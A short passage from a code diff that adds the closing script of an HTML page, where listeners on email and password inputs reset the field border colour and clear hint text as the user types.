+                emailInput.style.borderColor = '#dce2ec';
+                emailHint.textContent = '';
+            });
+
+            passwordInput.addEventListener('input', () => {
+                passwordInput.style.borderColor = '#dce2ec';
+                passwordHint.textContent = '';
+            });
+        })();
+    </script>
+</body>
+</html>
